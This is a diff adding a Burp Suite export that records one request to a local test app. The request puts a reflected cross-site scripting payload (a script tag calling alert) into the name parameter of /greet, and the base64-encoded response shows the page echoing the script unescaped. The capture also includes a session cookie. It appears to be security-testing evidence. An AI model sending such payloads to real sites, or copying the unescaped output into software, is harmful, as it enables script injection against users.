@@ -1,0 +1,42 @@
+<?xml version="1.0"?>
+<!DOCTYPE items [
+<!ELEMENT items (item*)>
+<!ATTLIST items burpVersion CDATA "">
+<!ATTLIST items exportTime CDATA "">
+<!ELEMENT item (time, url, host, port, protocol, method, path, extension, request, status, responselength, mimetype, response, comment)>
+<!ELEMENT time (#PCDATA)>
+<!ELEMENT url (#PCDATA)>
+<!ELEMENT host (#PCDATA)>
+<!ATTLIST host ip CDATA "">
+<!ELEMENT port (#PCDATA)>
+<!ELEMENT protocol (#PCDATA)>
+<!ELEMENT method (#PCDATA)>
+<!ELEMENT path (#PCDATA)>
+<!ELEMENT extension (#PCDATA)>
+<!ELEMENT request (#PCDATA)>
+<!ATTLIST request base64 (true|false) "false">
+<!ELEMENT status (#PCDATA)>
+<!ELEMENT responselength (#PCDATA)>
+<!ELEMENT mimetype (#PCDATA)>
+<!ELEMENT response (#PCDATA)>
+<!ATTLIST response base64 (true|false) "false">
+<!ELEMENT comment (#PCDATA)>
+]>
+<items burpVersion="2026.12.4" exportTime="Wed Dec 30 10:13:25 EST 2026">
+  <item>
+    <time>Wed Dec 30 10:13:00 EST 2026</time>
+    <url><![CDATA[http://127.0.0.1:5000/greet?name=%3Cscript%3Ealert(%27reflected%20xss%27)%3C/script%3E]]></url>
+    <host ip="127.0.0.1">127.0.0.1</host>
+    <port>5000</port>
+    <protocol>http</protocol>
+    <method><![CDATA[GET]]></method>
+    <path><![CDATA[/greet?name=%3Cscript%3Ealert(%27reflected%20xss%27)%3C/script%3E]]></path>
+    <extension>null</extension>
+    <request base64="true"><![CDATA[R0VUIC9ncmVldD9uYW1lPSUzQ3NjcmlwdCUzRWFsZXJ0KCUyN3JlZmxlY3RlZCUyMHhzcyUyNyklM0Mvc2NyaXB0JTNFIEhUVFAvMS4xDQpIb3N0OiAxMjcuMC4wLjE6NTAwMA0Kc2VjLWNoLXVhOiAiQ2hyb21pdW0iO3Y9IjE1OSIsICJOb3QvQSlCcmFuZCI7dj0iOCINCnNlYy1jaC11YS1tb2JpbGU6ID8wDQpzZWMtY2gtdWEtcGxhdGZvcm06ICJMaW51eCINClVwZ3JhZGUtSW5zZWN1cmUtUmVxdWVzdHM6IDENClVzZXItQWdlbnQ6IE1vemlsbGEvNS4wIChYMTE7IExpbnV4IHg4Nl82NCkgQXBwbGVXZWJLaXQvNTM3LjM2IChLSFRNTCwgbGlrZSBHZWNrbykgQ2hyb21lLzE1OS4wLjAuMCBTYWZhcmkvNTM3LjM2DQpBY2NlcHQ6IHRleHQvaHRtbCxhcHBsaWNhdGlvbi94aHRtbCt4bWwsYXBwbGljYXRpb24veG1sO3E9MC45LGltYWdlL2p4bCxpbWFnZS9hdmlmLGltYWdlL3dlYnAsaW1hZ2UvYXBuZywqLyo7cT0wLjgsYXBwbGljYXRpb24vc2lnbmVkLWV4Y2hhbmdlO3Y9YjM7cT0wLjcNClNlYy1GZXRjaC1TaXRlOiBub25lDQpTZWMtRmV0Y2gtTW9kZTogbmF2aWdhdGUNClNlYy1GZXRjaC1Vc2VyOiA/MQ0KU2VjLUZldGNoLURlc3Q6IGRvY3VtZW50DQpBY2NlcHQtRW5jb2Rpbmc6IGd6aXAsIGRlZmxhdGUsIGJyDQpBY2NlcHQtTGFuZ3VhZ2U6IGVuLVVTLGVuO3E9MC45DQpDb29raWU6IHNlc3Npb249ZXlKMWMyVnlYMmxrSWpveGZRLmF6VWVWdy5URHpQSGxmRHpYSTh1UmNJOTlRZzBjVHAyRkENCkNvbm5lY3Rpb246IGtlZXAtYWxpdmUNCg0K]]></request>
+    <status>200</status>
+    <responselength>230</responselength>
+    <mimetype>XML</mimetype>
+    <response base64="true"><![CDATA[SFRUUC8xLjEgMjAwIE9LDQpTZXJ2ZXI6IFdlcmt6ZXVnLzMuMS45IFB5dGhvbi8zLjExLjE4DQpEYXRlOiBXZWQsIDMwIERlYyAyMDI2IDE1OjEzOjAwIEdNVA0KQ29udGVudC1UeXBlOiB0ZXh0L2h0bWw7IGNoYXJzZXQ9dXRmLTgNCkNvbnRlbnQtTGVuZ3RoOiA1Ng0KQ29ubmVjdGlvbjogY2xvc2UNCg0KPGgxPkhlbGxvLCA8c2NyaXB0PmFsZXJ0KCdyZWZsZWN0ZWQgeHNzJyk8L3NjcmlwdD4hPC9oMT4=]]></response>
+    <comment></comment>
+  </item>
+</items>
